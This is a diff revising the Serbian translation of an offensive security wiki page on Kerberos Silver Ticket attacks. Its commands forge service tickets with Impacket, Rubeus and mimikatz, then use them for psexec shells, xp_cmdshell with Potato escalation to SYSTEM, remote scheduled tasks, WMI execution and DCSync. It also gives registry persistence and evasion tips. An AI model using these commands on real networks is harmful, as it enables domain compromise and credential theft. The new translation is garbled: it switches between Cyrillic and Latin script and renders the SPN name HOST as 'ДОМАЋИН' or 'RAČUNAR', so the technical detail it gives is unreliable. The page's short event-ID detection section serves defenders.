@@ -1,27 +1,27 @@
-# Silver Ticket
+# <span class="translation-source-anchor" id="silver-ticket"></span>Сребрна карта
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
 
-## Silver ticket
+## <span class="translation-source-anchor" id="silver-ticket-1"></span>Srebrna karta
 
-Napad **Silver Ticket** podrazumeva eksploataciju servisnih tiketa u Active Directory (AD) okruženjima. Ova metoda se oslanja na **pribavljanje NTLM hash-a servisnog naloga**, kao što je nalog računara, radi falsifikovanja TGS (Ticket Granting Service) tiketa. Pomoću ovog falsifikovanog tiketa, napadač može da pristupi određenim servisima na mreži i **da se predstavlja kao bilo koji korisnik**, obično s ciljem sticanja administratorskih privilegija. Naglašava se da je korišćenje AES ključeva za falsifikovanje tiketa bezbednije i teže za otkrivanje.<sup>[[1]](#references)[[2]](#references)</sup>
+Napad **srebrnom kartom** podrazumeva iskorišćavanje servisnih tiketa u okruženjima Active Directory (AD). Ovaj metod se oslanja na **pribavljanje NTLM heša servisnog naloga**, kao što je računarsko ime naloga, radi falsifikovanja tiketa za dodelu usluge (TGS). Pomoću ovog falsifikovanog tiketa napadač može da pristupi određenim mrežnim uslugama, **predstavljajući se kao bilo koji korisnik**, obično s ciljem sticanja administratorskih privilegija. Naglašava se da je korišćenje AES ključeva za falsifikovanje tiketa bezbednije i teže za otkrivanje.<sup>[[1]](#references)[[2]](#references)</sup>
 
 > [!WARNING]
-> Silver Tickets je teže otkriti nego Golden Tickets zato što je potreban samo **hash servisnog naloga**, a ne naloga krbtgt. Međutim, ograničeni su na određeni servis koji ciljaju. Štaviše, dovoljno je ukrasti lozinku korisnika.
-Štaviše, ako kompromitujete **lozinku naloga sa SPN-om**, možete da je iskoristite za kreiranje Silver Ticket-a kojim se predstavljate kao bilo koji korisnik tog servisa.
+> Srebrne karte je teže otkriti nego zlatne karte, jer zahtevaju samo **heš servisnog naloga**, a ne naloga krbtgt. Međutim, ograničene su na konkretnu uslugu koju ciljaju. Štaviše, dovoljna je i sama krađa korisničke lozinke.
+Štaviše, ako kompromitujete **lozinku naloga sa SPN-om** , možete je iskoristiti za pravljenje srebrne karte kojom se predstavljate kao bilo koji korisnik te usluge.
 
-### Savremene Kerberos promene (domeni koji koriste samo AES)
+### <span class="translation-source-anchor" id="modern-kerberos-changes-aes-only-domains"></span>Savremene promene Kerberosa (domeni koji koriste samo AES)
 
-- Windows ažuriranja počevši od **8 Nov 2022 (KB5021131)** podrazumevano koriste **AES session keys** za servisne tikete kada je to moguće i postepeno ukidaju RC4. Očekuje se da će DC-ovi do sredine 2026. podrazumevano imati **isključen** RC4, pa će oslanjanje na NTLM/RC4 hash-eve za Silver Tickets sve češće dovoditi do greške `KRB_AP_ERR_MODIFIED`. Uvek izvucite **AES ključeve** (`aes256-cts-hmac-sha1-96` / `aes128-cts-hmac-sha1-96`) za ciljni servisni nalog.<sup>[[5]](#references)</sup>
-- Ako je `msDS-SupportedEncryptionTypes` servisnog naloga ograničen na AES, morate da falsifikujete tiket pomoću `/aes256` ili `-aesKey`; RC4 (`/rc4` ili `-nthash`) neće raditi čak ni ako imate NTLM hash.<sup>[[6]](#references)</sup>
-- gMSA/nalozi računara menjaju se svakih 30 dana; pre falsifikovanja tiketa, iz LSASS-a, Secretsdump/NTDS-a ili DCsync-a izvucite **trenutni AES ključ**.
-- OPSEC: podrazumevano trajanje tiketa u alatima često je **10 godina**; podesite realno trajanje (npr. `-duration 600` minuta) da biste izbegli otkrivanje zbog neuobičajenog trajanja.<sup>[[6]](#references)</sup>
+- Ažuriranja operativnog sistema Windows počevši od **8. novembra 2022. (KB5021131)** podrazumevano koriste **AES sesijske ključeve** za servisne tikete kada je to moguće, uz postepeno ukidanje RC4. Očekuje se da će RC4 na kontrolerima domena (DC) biti **podrazumevano onemogućen do sredine 2026.**, pa oslanjanje na NTLM/RC4 heševe za srebrne karte sve češće neće uspevati, uz grešku `KRB_AP_ERR_MODIFIED`. Uvek izdvojte **AES ključeve** (`aes256-cts-hmac-sha1-96` / `aes128-cts-hmac-sha1-96`) za ciljni servisni nalog.<sup>[[5]](#references)</sup>
+- Ako je atribut servisnog naloga `msDS-SupportedEncryptionTypes` ograničen na AES, morate da falsifikujete kartu pomoću opcije `/aes256` ili `-aesKey`; RC4 (`/rc4` ili `-nthash`) neće raditi čak ni ako imate NTLM heš.<sup>[[6]](#references)</sup>
+- gMSA/računarski nalozi rotiraju se svakih 30 dana; pre falsifikovanja izdvojte **trenutni AES ključ** iz LSASS-a, pomoću Secretsdump/NTDS ili DCsync-a.
+- OPSEC: podrazumevano trajanje tiketa u alatima često iznosi **10 godina**; podesite realistična trajanja (npr. `-duration 600` minuta) da biste izbegli otkrivanje zbog neuobičajeno dugog trajanja.<sup>[[6]](#references)</sup>
 
-Za kreiranje tiketa koriste se različiti alati u zavisnosti od operativnog sistema:
+Za pravljenje tiketa koriste se različiti alati, u zavisnosti od operativnog sistema:
 
-### Na Linuxu
+### <span class="translation-source-anchor" id="on-linux"></span>U Linuxu
 
 ```bash
 # Forge with AES instead of RC4 (supports gMSA/machine accounts)
@@ -38,7 +38,7 @@ export KRB5CCNAME=/root/impacket-examples/<TICKET_NAME>.ccache
 python psexec.py <DOMAIN>/<USER>@<TARGET> -k -no-pass
 ```
 
-### Na Windows-u
+### <span class="translation-source-anchor" id="on-windows"></span>U Windowsu
 
 ```bash
 # Using Rubeus to request a service ticket and inject (works when you already have a TGT)
@@ -61,11 +61,11 @@ mimikatz.exe "kerberos::ptt <TICKET_FILE>"
 .\PsExec.exe -accepteula \\<TARGET> cmd
 ```
 
-CIFS servis je istaknut kao česta meta za pristup sistemu datoteka žrtve, ali i druge usluge, poput HOST i RPCSS, mogu se iskoristiti za zadatke i WMI upite.
+Usluga CIFS ističe se kao česta meta za pristup žrtvinom sistemu datoteka, ali se i druge usluge, poput HOST i RPCSS, mogu iskoristiti za izvršavanje zadataka i WMI upite.
 
-### Primer: MSSQL servis (MSSQLSvc) + Potato do SYSTEM
+### <span class="translation-source-anchor" id="example-mssql-service-mssqlsvc--potato-to-system"></span>Primer: usluga MSSQL (MSSQLSvc) + Potato do SYSTEM-a
 
-Ako imate NTLM hash (ili AES ključ) naloga koji poseduje **registrovani, tačan SQL service SPN**, falsifikovani servisni tiket može biti prihvaćen od strane tog servisa. Klasa servisa i ime hosta u tiketu moraju da odgovaraju stvarnom SPN-u; nemojte pretpostavljati da svaka instalacija koristi `MSSQLSvc/`. Navedeni identitet takođe mora biti mapiran na SQL login sa potrebnim dozvolama za omogućavanje i pokretanje `xp_cmdshell`. Uspešne `xp_cmdshell` komande izvršavaju se pod identitetom procesa SQL servisa (ili pod identitetom konfigurisanog proxy-ja za pozivaoce koji nisu sysadmin). Pre nego što razmotrite zaseban Potato put, proverite da li su u tom **token-u procesa** omogućene privilegije `SeImpersonatePrivilege`; sama konfiguracija servisa ili SPN to ne dokazuju.<sup>[[4]](#references)</sup>
+Ako imate NTLM heš (ili AES ključ) naloga koji poseduje **registrovani, tačni SPN za SQL uslugu**, ta usluga može da prihvati falsifikovani servisni tiket. Klasa usluge i ime hosta u tiketu moraju da odgovaraju stvarnom SPN-u; nemojte pretpostavljati da svaka instalacija koristi `MSSQLSvc/`. Prijavljeni identitet takođe mora da bude povezan sa SQL prijavom koja ima dozvole potrebne za omogućavanje i pokretanje `xp_cmdshell`. Uspešne `xp_cmdshell` komande izvršavaju se pod identitetom procesa SQL servisa (ili konfigurisanog posrednika za pozivaoce koji nisu sysadmin). Proverite da li je za taj **token procesa** omogućen `SeImpersonatePrivilege` pre nego što razmotrite zaseban Potato put; sama konfiguracija servisa ili SPN to ne dokazuje.<sup>[[4]](#references)</sup>
 
 ```bash
 # Forge a silver ticket for MSSQLSvc (AES example)
@@ -78,7 +78,7 @@ impacket-mssqlclient -k -no-pass <DOMAIN>/administrator@<host.fqdn>:1433 \
   -q "EXEC sp_configure 'show advanced options',1;RECONFIGURE;EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell 'whoami'"
 ```
 
-- Ako dobijeni kontekst ima SeImpersonatePrivilege (što je često slučaj kod servisnih naloga), upotrebite Potato varijantu da biste dobili SYSTEM:
+- Ako rezultujući kontekst ima SeImpersonatePrivilege (što je često slučaj sa servisnim nalozima), upotrebite neku varijantu Potato tehnike da biste dobili SYSTEM:
 
 ```bash
 # On the target host (via xp_cmdshell or interactive), run e.g. PrintSpoofer/GodPotato
@@ -99,42 +99,42 @@ Pregled Potato tehnika:
 ../windows-local-privilege-escalation/roguepotato-and-printspoofer.md
 {{#endref}}
 
-## Dostupne usluge
+## <span class="translation-source-anchor" id="available-services"></span>Dostupne usluge
 
-| Tip usluge                               | Silver Tickets za uslugu                                                    |
-| ---------------------------------------- | --------------------------------------------------------------------------- |
-| WMI                                      | <p>HOST</p><p>RPCSS</p>                                                     |
-| PowerShell Remoting                      | <p>HOST</p><p>HTTP</p><p>U zavisnosti od OS-a, takođe:</p><p>WSMAN</p><p>RPCSS</p> |
-| WinRM                                    | <p>HOST</p><p>HTTP</p><p>U nekim slučajevima možete zatražiti samo: WINRM</p> |
-| Scheduled Tasks                          | HOST                                                                        |
-| Windows File Share, takođe psexec        | CIFS                                                                        |
-| LDAP operacije, uključujući DCSync       | LDAP                                                                        |
-| Windows Remote Server Administration Tools | <p>RPCSS</p><p>LDAP</p><p>CIFS</p>                                         |
-| Golden Tickets                           | krbtgt                                                                      |
+| Tip usluge                               | Silver tickets za usluge                                                     |
+| ------------------------------------------ | -------------------------------------------------------------------------- |
+| WMI                                        | <p>ДОМАЋИН</p><p>RPCSS</p>                                                    |
+| PowerShell udaljeno upravljanje                        | <p>HOST</p><p>HTTP</p><p>U zavisnosti od OS-a, takođe:</p><p>WSMAN</p><p>RPCSS</p> |
+| WinRM                                      | <p>HOST</p><p>HTTP</p><p>U nekim slučajevima možete jednostavno zatražiti: WINRM</p> |
+| Planirani zadaci                            | ДОМАЋИН                                                                       |
+| Windows deljenje datoteka, kao i psexec            | CIFS                                                                       |
+| LDAP operacije, uključujući DCSync           | LDAP                                                                       |
+| Windows alati za administraciju udaljenih servera | <p>RPCSS</p><p>LDAP</p><p>CIFS</p>                                         |
+| Golden tickets                             | krbtgt                                                                     |
 
-Koristeći **Rubeus**, možete **zatražiti sve** ove tikete pomoću parametra:
+Pomoću **Rubeus** možete **zatražiti sve** ove tikete koristeći parametar:
 
 - `/altservice:host,RPCSS,http,wsman,cifs,ldap,krbtgt,winrm`
 
-### ID-jevi događaja za Silver tickets
+### <span class="translation-source-anchor" id="silver-tickets-event-ids"></span>ID-jevi događaja za Silver tikete
 
-- 4624: Prijava naloga
-- 4634: Odjava naloga
-- 4672: Prijava administratora
-- **Nepostojanje prethodnog događaja 4768/4769 na DC-u** za istog klijenta/uslugu čest je pokazatelj da je falsifikovani TGS direktno predstavljen usluzi.
-- Neuobičajeno dugo trajanje tiketa ili neočekivani tip šifrovanja (RC4 kada domen zahteva AES) takođe se ističu u podacima 4769/4624.
+- 4624: prijava na nalog
+- 4634: odjava sa naloga
+- 4672: administratorska prijava
+- **Na kontroleru domena nema prethodnog događaja 4768/4769** za istog klijenta/uslugu, što je čest pokazatelj da je falsifikovani TGS direktno prosleđen usluzi.
+- Neuobičajeno dugo trajanje tiketa ili neočekivana vrsta šifrovanja (RC4 kada domen zahteva AES) takođe se ističu u podacima 4769/4624.
 
-## Persistence
+## <span class="translation-source-anchor" id="persistence"></span>Перзистентност
 
-Da biste sprečili mašine da menjaju lozinku svakih 30 dana, postavite `HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\DisablePasswordChange = 1` ili možete postaviti `HKLM\SYSTEM\CurrentControlSet\Services\NetLogon\Parameters\MaximumPasswordAge` na vrednost veću od 30 dana, kako biste odredili period rotacije lozinke mašine.<sup>[[3]](#references)</sup>
+Da biste sprečili mašine da menjaju lozinku svakih 30 dana, podesite `HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\DisablePasswordChange = 1` ili možete podesiti `HKLM\SYSTEM\CurrentControlSet\Services\NetLogon\Parameters\MaximumPasswordAge` na vrednost veću od 30 dana kako biste odredili period rotacije, odnosno kada lozinku mašine treba promeniti.<sup>[[3]](#references)</sup>
 
-## Zloupotreba service tiketa
+## <span class="translation-source-anchor" id="abusing-service-tickets"></span>Zloupotreba servisnih tiketa
 
-U sledećim primerima zamislimo da je tiket preuzet lažnim predstavljanjem administratorskog naloga.
+U sledećim primerima pretpostavimo da je tiket preuzet lažnim predstavljanjem administratorskog naloga.
 
 ### CIFS
 
-Pomoću ovog tiketa moći ćete da pristupite fasciklama `C$` i `ADMIN$` putem **SMB-a** (ako su izložene) i kopirate datoteke u deo udaljenog sistema datoteka, tako što ćete uraditi nešto poput:
+Pomoću ovog tiketa moći ćete da pristupite fasciklama `C$` i `ADMIN$` preko **SMB-a** (ako su dostupne) i da kopirate datoteke na deo udaljenog sistema datoteka, na primer ovako:
 
 ```bash
 dir \\vulnerable.computer\C$
@@ -142,7 +142,7 @@ dir \\vulnerable.computer\ADMIN$
 copy afile.txt \\vulnerable.computer\C$\Windows\Temp
 ```
 
-Takođe ćete moći da dobijete shell na hostu ili da izvršavate proizvoljne komande pomoću **psexec**:
+Moći ćete i da dobijete ljusku na hostu ili da izvršavate proizvoljne komande pomoću **psexec**:
 
 
 {{#ref}}
@@ -151,7 +151,7 @@ Takođe ćete moći da dobijete shell na hostu ili da izvršavate proizvoljne ko
 
 ### HOST
 
-Sa ovom dozvolom možete da kreirate zakazane zadatke na udaljenim računarima i da izvršavate proizvoljne komande:
+Uz ovu dozvolu možete da kreirate zakazane zadatke na udaljenim računarima i izvršavate proizvoljne komande:
 
 ```bash
 #Check you have permissions to use schtasks over a remote server
@@ -167,7 +167,7 @@ schtasks /Run /S mcorp-dc.moneycorp.local /TN "SomeTaskName"
 
 ### HOST + RPCSS
 
-Pomoću ovih tiketa možete da izvršite WMI na sistemu žrtve:
+Pomoću ovih tiketa možete **da izvršavate WMI na žrtvinom sistemu**:
 
 ```bash
 #Check you have enough privileges
@@ -179,22 +179,22 @@ Invoke-WmiMethod win32_process -ComputerName $Computer -name create -argumentlis
 wmic remote.computer.local list full /format:list
 ```
 
-Pronađite **više informacija o wmiexec-u** na sledećoj stranici:
+Više informacija o alatki **wmiexec** potražite na sledećoj stranici:
 
 
 {{#ref}}
 ../lateral-movement/wmiexec.md
 {{#endref}}
 
-### HOST + WSMAN (WINRM)
+### <span class="translation-source-anchor" id="host--wsman-winrm"></span>RAČUNAR + WSMAN (WINRM)
 
-Ako imate winrm pristup računaru, možete mu **pristupiti** i čak dobiti PowerShell:
+Uz WinRM pristup računaru možete **da mu pristupite** , pa čak i da dobijete PowerShell:
 
 ```bash
 New-PSSession -Name PSC -ComputerName the.computer.name; Enter-PSSession PSC
 ```
 
-Pogledajte sledeću stranicu da biste saznali **više načina za povezivanje sa udaljenim hostom pomoću winrm**:
+Na sledećoj stranici pogledajte **još načina za povezivanje sa udaljenim hostom pomoću WinRM-a**:
 
 
 {{#ref}}
@@ -202,17 +202,17 @@ Pogledajte sledeću stranicu da biste saznali **više načina za povezivanje sa 
 {{#endref}}
 
 > [!WARNING]
-> Imajte na umu da **winrm mora biti aktivan i da mora osluškivati** na udaljenom računaru da biste mu pristupili.
+> Imajte na umu da **WinRM mora biti aktivan i da osluškuje** na udaljenom računaru da biste mu pristupili.
 
 ### LDAP
 
-Uz ovu privilegiju možete da izvezete bazu podataka DC-a pomoću **DCSync**:
+Са овом привилегијом можете да избаците базу података контролера домена помоћу **DCSync**:
 
 ```
 mimikatz(commandline) # lsadump::dcsync /dc:pcdc.domain.local /domain:domain.local /user:krbtgt
 ```
 
-**Saznajte više o DCSync** na sledećoj stranici:
+**Сазнајте више о DCSync-у** на следећој страници:
 
 
 {{#ref}}
@@ -220,13 +220,13 @@ dcsync.md
 {{#endref}}
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Kerberos: Silver Tickets - ired.team](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/kerberos-silver-tickets)
-- [2] [Kerberos (II): Kako napasti Kerberos? - Tarlogic](https://www.tarlogic.com/blog/how-to-attack-kerberos/)
-- [3] [Proces lozinke naloga računara - Microsoft Tech Community](https://techcommunity.microsoft.com/blog/askds/machine-account-password-process/396027)
-- [4] [HTB Sendai – 0xdf: Silver Ticket + putanja Potato](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
-- [5] [KB5021131: Kerberos hardening i ukidanje RC4](https://support.microsoft.com/en-us/topic/kb5021131-how-to-manage-the-kerberos-protocol-changes-related-to-cve-2022-37966-fd837ac3-cdec-4e76-a6ec-86e67501407d)
-- [6] [Trenutne opcije za Impacket ticketer.py (AES/keytab/duration)](https://kb.offsec.nl/tools/framework/impacket/ticketer-py/)
+- [1] [Kerberos: сребрне карте - ired.team](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/kerberos-silver-tickets)
+- [2] [Kerberos (II): Како напасти Kerberos? - Tarlogic](https://www.tarlogic.com/blog/how-to-attack-kerberos/)
+- [3] [Процес лозинке налога машине - Microsoft Tech Community](https://techcommunity.microsoft.com/blog/askds/machine-account-password-process/396027)
+- [4] [HTB Sendai – 0xdf: сребрна карта + Potato путања](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
+- [5] [KB5021131 Kerberos ојачавање и укидање RC4](https://support.microsoft.com/en-us/topic/kb5021131-how-to-manage-the-kerberos-protocol-changes-related-to-cve-2022-37966-fd837ac3-cdec-4e76-a6ec-86e67501407d)
+- [6] [Тренутне опције за Impacket ticketer.py (AES/keytab/трајање)](https://kb.offsec.nl/tools/framework/impacket/ticketer-py/)
 
 {{#include ../../banners/hacktricks-training.md}}
